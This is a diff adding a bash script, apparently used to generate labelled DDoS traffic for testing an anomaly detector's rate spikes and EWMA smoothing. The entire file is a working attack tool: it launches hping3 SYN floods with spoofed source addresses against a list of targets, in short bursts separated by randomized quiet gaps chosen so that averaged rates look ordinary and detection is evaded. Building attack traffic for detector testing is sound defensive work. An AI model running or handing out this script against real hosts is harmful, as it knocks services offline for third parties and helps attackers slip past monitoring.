@@ -1,0 +1,34 @@
+#!/bin/bash
+# DDoS label. Short floods separated by quiet gaps, so the average rate
+# over a long window looks ordinary even though each burst is well above
+# baseline. Tests whether rate_z spikes are caught, or smoothed away by the
+# EWMA's asymmetric decay.
+#
+# Usage: sudo ./pulse_flood [targets_file] [source_ips_file] [duration_s] [on_s] [off_s]
+
+set -e
+TARGETS_FILE="${1:-/tmp/targets.txt}"
+SOURCES_FILE="${2:-/tmp/source_ips.txt}"
+DURATION="${3:-300}"
+ON="${4:-8}"
+OFF="${5:-20}"
+
+mapfile -t TARGETS < "$TARGETS_FILE"
+mapfile -t SOURCES < "$SOURCES_FILE"
+END=$((SECONDS + DURATION))
+
+while [[ $SECONDS -lt $END ]]; do
+    PIDS=()
+    i=0
+    for src in "${SOURCES[@]}"; do
+        target="${TARGETS[$((i % ${#TARGETS[@]}))]}"
+        timeout "$ON" hping3 -S -p "${target##*:}" -a "$src" -i u500 \
+            "${target%%:*}" >/dev/null 2>&1 &
+        PIDS+=($!)
+        i=$((i + 1))
+    done
+    echo "pulse_flood: burst at $SECONDS"
+    wait "${PIDS[@]}" 2>/dev/null || true
+    sleep $(( OFF / 2 + RANDOM % (OFF + 1) ))
+done
+echo "Done."
